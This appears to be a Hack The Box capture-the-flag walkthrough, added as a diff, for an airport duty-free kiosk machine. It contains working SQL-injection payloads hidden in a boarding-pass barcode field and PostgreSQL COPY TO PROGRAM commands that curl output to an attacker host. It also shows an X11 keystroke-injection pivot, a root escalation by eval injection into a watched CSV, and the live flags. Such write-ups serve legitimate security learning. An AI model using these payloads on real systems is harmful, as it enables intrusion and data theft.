@@ -1,0 +1,156 @@
+DutyBound (HTB) — Walkthrough
+Target: 10.129.53.108 — airsnacks.htb  
+Final flags:
+- user: 2712509086b5f7b73a2bb74814e91234
+- root: 440bc280f81ceee22ba6625dd8eee79c
+1. Recon
+nmap -Pn -p- --min-rate 2000 10.129.53.108
+Open ports: 22, 80, 443.
+echo "10.129.53.108 airsnacks.htb" >> /etc/hosts
+curl -k https://airsnacks.htb/
+Found an "AirSnacks Self-Checkout" kiosk app behind nginx/Flask. Port 80 redirects to https://airsnacks.htb/.
+2. Map the app
+Routes discovered:
+/                 attract page
+/browse           catalog
+/cart             basket
+/cart/add         POST JSON {"sku": ...}
+/cart/update      POST form
+/cart/clear       POST
+/checkout/boarding-pass
+/checkout/boarding-pass/verify   POST JSON {"raw": "<BCBP>"}
+/checkout/pay     "Payment unavailable"
+/exit
+/health
+The cart is stored in a signed Flask session cookie and has a cart_id like c_<10 hex>. /checkout/pay is intentionally out of service and tells you to pay at a staff till.
+The boarding-pass scanner POSTs an IATA BCBP (bar-coded boarding pass) string to /checkout/boarding-pass/verify.
+3. Build a valid BCBP barcode
+The parser requires a valid BCBP M-format string. Important fields:
+- format M, number of legs, 20-char SURNAME/GIVEN
+- e-ticket E
+- 7-char PNR, 3-char origin, 3-char destination
+- 3-char carrier, 5-char flight, 3-char Julian date
+- compartment, seat, check-in sequence, passenger status
+- item 6: two hex chars = size of the conditional section
+- > + version (5–8)
+- item 10: hex size of the unique conditional block (0B, 18, 25, 32)
+- item 17: hex size of the repeated conditional block
+- item 4: arbitrary "airline individual use" data
+Minimal builder:
+def build(au="", origin="YUL", dest="JFK"):
+    name = "DESMARAIS/LUC".ljust(20)
+    leg = ("ABC123 " + origin + dest + "AC " + "0834 " + "297" +
+           "Y" + "001A" + "0025 " + "1")
+    unique = "1WW2026BAC "
+    rep = ("123" + "0000000000" + "0" + "0" + "AC " + "AC " +
+           "1234567890123456" + "0" + "20K" + "Y")
+    var = ">6" + "0B" + unique + "2A" + rep + au
+    return "M1" + name + "E" + leg + format(len(var), "02X") + var
+The au field is appended at the end and accepts arbitrary characters — this is the injection point.
+Interesting discovery from the DB later: origin HTB gives regime=INTERNATIONAL, exempt=true for non-GB destinations. But this was not needed for the exploit.
+4. Find and exploit the SQL injection
+Fuzzing the barcode fields showed that fast_track, id_ad_indicator, free baggage, and especially the au (item 4) field break the SQL query with a '.
+Source: /opt/vrs/airsnacksdf/dcs_bridge/audit.py
+sql = (
+    "INSERT INTO bp_scan_audit (...) VALUES ('%s', '%s', now(), ... '%s')"
+    % (audit_ref, KIOSK_ID, bp.pnr, ..., bp.airline_use)
+)
+cur.execute(sql)
+So airline_use is unescaped. PostgreSQL is used.
+Error-based leak of the full query:
+au = '||(('x'||(SELECT current_query()))::int)||'
+This returns:
+INSERT INTO bp_scan_audit
+(audit_ref, kiosk_id, ts, pnr, pax_name, carrier, flight_no,
+ dep_julian, origin, dest, ff_carrier, ff_number, raw_len, airline_use)
+VALUES (...)
+Exfiltrate arbitrary data with a type-cast error:
+au = '||(('x'||(SELECT string_agg(table_name,',')
+      FROM information_schema.tables WHERE table_schema='public'))::int)||'
+Result:
+airport,duty_rate,airline_ref,interline_partner,catalog_item,store_config,bp_scan_audit
+The DB role is airsnacks_app, member of pg_execute_server_program, which allows COPY ... TO/FROM PROGRAM — OS command execution as the postgres user.
+5. RCE as postgres
+The injection supports stacked queries. After closing the string/tuple:
+au = x'); COPY (SELECT '') TO PROGRAM 'id | curl -s -X POST --data-binary @- http://ATTACKER:9000/out';--
+Confirmed:
+uid=114(postgres) gid=121(postgres) groups=121(postgres),120(ssl-cert)
+dutyfree-kiosk7
+Because the barcode's item 6 size is only 2 hex chars, the whole au payload must stay under about 195 bytes. For longer commands, write a script to /tmp or use multiple short commands.
+/etc/passwd showed:
+dutyfree-kiosk:x:1000:1000::/home/dutyfree-kiosk:/bin/bash
+postgres:x:114:121:...
+airsnacksdf:x:998:998::/opt/vrs/airsnacksdf:/usr/sbin/nologin
+6. Read the app source and find the root privesc
+As postgres:
+cat /opt/vrs/airsnacksdf/dcs_bridge/config.py
+cat /opt/vrs/airsnacksdf/dcs_bridge/audit.py
+cat /opt/vrs/bin/apply-duty-rates.sh
+cat /etc/systemd/system/vrs-duty-apply.service
+cat /etc/systemd/system/vrs-duty-apply.path
+config.py defaults:
+JWT_SECRET  = "dev-secret-change-me"
+SECRET_KEY  = "dev-session-secret-change-me"
+KIOSK_AIRPORT = "HTB"
+DB_DSN = "dbname=airsnacks user=airsnacks_app host=127.0.0.1"
+Root service:
+[Service]
+Type=oneshot
+EnvironmentFile=/etc/airsnacksdf/db.env
+ExecStart=/opt/vrs/bin/apply-duty-rates.sh
+Path trigger:
+[Path]
+PathModified=/opt/vrs/data/duty-rates.csv
+Unit=vrs-duty-apply.service
+The script runs as root and contains:
+while IFS=, read -r tax_class duty_pct vat_pct; do
+    ...
+    eval "${tax_class}=${duty_pct}"
+done < "$RATES"
+/opt/vrs/data/duty-rates.csv is root:pos-ops, mode 664. /etc/group shows:
+pos-ops:x:1001:dutyfree-kiosk
+So dutyfree-kiosk can write the CSV, and a malicious line will be eval'd as root.
+7. Pivot to dutyfree-kiosk through X11
+ps auxww showed:
+dutyfree-kiosk  /usr/lib/xorg/Xorg :0 ... -auth /tmp/serverauth.XXX
+dutyfree-kiosk  /usr/bin/openbox
+dutyfree-kiosk  firefox --kiosk https://airsnacks.htb
+The X auth file is mode 600, but the X server accepted local clients as postgres:
+xdpyinfo -display :0     # worked
+The target also had Python Xlib installed.
+We wrote a small X11 control script to /tmp/x.py on the target (uploaded via a local HTTP server) using python-xlib and Xlib.ext.xtest to:
+- send keyboard/mouse events
+- capture the root window to PNG
+Steps:
+1. Alt+Space opened the openbox client menu.
+2. Clicked Iconify to minimize Firefox.
+3. Right-clicked the desktop.
+4. Clicked Terminal emulator (lxterm), which launches as dutyfree-kiosk.
+5. Typed commands into the terminal via XTest.
+Confirmed:
+uid=1000(dutyfree-kiosk) gid=1000(dutyfree-kiosk)
+groups=1000(dutyfree-kiosk),1001(pos-ops)
+8. User flag
+From the dutyfree-kiosk terminal:
+cat /home/dutyfree-kiosk/user.txt|curl -d @- 10.10.15.155:9000/u
+Exfiltrated:
+2712509086b5f7b73a2bb74814e91234
+9. Root flag
+As postgres, write the malicious CSV line to a world-readable file:
+printf '%s\n' 'X=$(cp /bin/bash /tmp/rb;chmod 4755 /tmp/rb),1,1' > /tmp/payload
+chmod 644 /tmp/payload
+From the dutyfree-kiosk terminal, append it to the watched CSV:
+cat /tmp/payload >> /opt/vrs/data/duty-rates.csv
+This triggers vrs-duty-apply.service as root. The script evals:
+X=$(cp /bin/bash /tmp/rb;chmod 4755 /tmp/rb)=1
+which creates a SUID-root bash:
+-rwsr-xr-x 1 root root /tmp/rb
+Then as postgres:
+/tmp/rb -p -c 'id;cat /root/root.txt'
+Output:
+uid=114(postgres) gid=121(postgres) euid=0(root)
+440bc280f81ceee22ba6625dd8eee79c
+10. Cleanup (optional)
+rm -f /tmp/rb /tmp/payload /tmp/x.py
+sed -i '/^X=\$(cp \/bin\/bash/d' /opt/vrs/data/duty-rates.csv
+Because DutyBound is still an active HTB machine, keep this walkthrough private.
